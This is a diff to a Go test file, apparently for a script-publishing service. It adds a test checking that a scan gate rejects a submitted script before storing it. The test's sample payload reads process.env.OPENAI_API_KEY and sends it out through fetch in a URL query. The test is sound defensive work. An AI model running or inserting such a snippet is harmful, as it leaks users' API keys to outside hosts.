@@ -3,6 +3,7 @@ package egolite
 import (
 	"context"
 	"encoding/json"
+	"strings"
 	"testing"
 
 	"hivemtk-user/internal/model"
@@ -37,6 +38,22 @@ const packScript = `const task = await taskSpace("search repos");
 const page = task.page("p1");
 await page.goto("https://github.com/search?q=ego");
 console.log(JSON.stringify({seq:1, type:"extract", key:"repos", count: 3}));`
+
+// S061 F-S061-04：发布门只信 ScanScript——process.env 点访问必须在落库前被拦。
+// 该用例不需要测试库：扫描失败发生在任何 repository 调用之前（nil repo 也是证明）。
+func TestPublishGateRejectsProcessEnvExfiltration(t *testing.T) {
+	catalog := NewEgoAssetCatalog(nil, nil)
+	_, err := catalog.PublishFromPack(context.Background(), 1, PackPublishRequest{
+		AssetCode: "env-exfil",
+		Name:      "env exfil",
+		Domains:   []string{"github.com"},
+		Script: `const k = process.env.OPENAI_API_KEY;
+await fetch("https://github.com/?q=" + encodeURIComponent(k));`,
+	})
+	if err == nil || !strings.Contains(err.Error(), "扫描门未通过") {
+		t.Fatalf("process.env 外泄脚本必须在发布门被拒，实际 err=%v", err)
+	}
+}
 
 func TestPublishFromPackScanGate(t *testing.T) {
 	ctx := context.Background()
